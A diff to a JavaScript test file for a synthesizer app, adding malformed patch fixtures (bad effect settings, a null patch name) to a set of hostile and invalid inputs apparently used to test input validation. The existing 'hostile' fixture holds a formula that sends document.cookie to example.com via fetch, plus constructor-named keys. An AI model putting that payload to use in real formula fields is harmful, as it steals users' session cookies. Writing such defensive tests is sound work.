@@ -54,10 +54,12 @@ const adsr = (n, one = { attack: 0.5, decay: 0.2, sustain: 0.5, release: 1 }) =>
 const given = {
   hostile: { bpm: 91, formulaX: 'fetch("https://example.com/" + document.cookie)', formulaY: 'w/', qMod: 1e9, baseFreq: 'loud', adsr: adsr(10000, {}), enabledVoices: [true], rack: { model: 'constructor' }, constructor: 1 },
   'out of range': { baseFreq: -5, glide: 1e300, scanCenterX: 7, triggerThreshold: -1, rootNoteIndex: 99, changeAmount: 0 },
-  'wrong kinds': { bpm: true, isScaleLocked: 1, isEvolving: 'true', voiceCount: '8', scaleName: 3, glide: null, playOnChange: null, scanSpeed: 2 },
+  'wrong kinds': { bpm: true, patchName: 5, isScaleLocked: 1, isEvolving: 'true', voiceCount: '8', scaleName: 3, glide: null, playOnChange: null, scanSpeed: 2 },
   'lists of the wrong length': { adsr: adsr(15), enabledVoices: new Array(17).fill(false), voiceWaveShapes: new Array(16).fill('nonsense'), fewVoicesOn: new Array(8).fill(false), bpm: 77 },
   'one bad voice': { adsr: [...adsr(15), { attack: 1, decay: 1, sustain: 1 }], voiceWaveShapes: [...new Array(15).fill('sine'), 'Brass'], bpm: 78 },
   'a formula too long': { formulaX: `w/2${' '.repeat(2000)}`, formulaY: 'h/2', bpm: 79 },
+  'effects': { characterEffect: 'drive', characterParams: { drive: 0.2, tone: 4, stranger: 0.5 }, movementEffect: 'nonsense', movementParams: { rate: 'fast' }, diffusionEffect: 'space', diffusionParams: [1], textureParams: { on: true }, patchName: 'Deep Sea Echo' },
+  'made from no shipped patch': { patchName: null, bpm: 81 },
   'a rack, part of it': { rack: { model: 'bell', bed: 'none', timbre: 0.5 }, bpm: 80 },
 };
 const cutDown = Object.fromEntries(Object.entries(given).map(([what, data]) => {
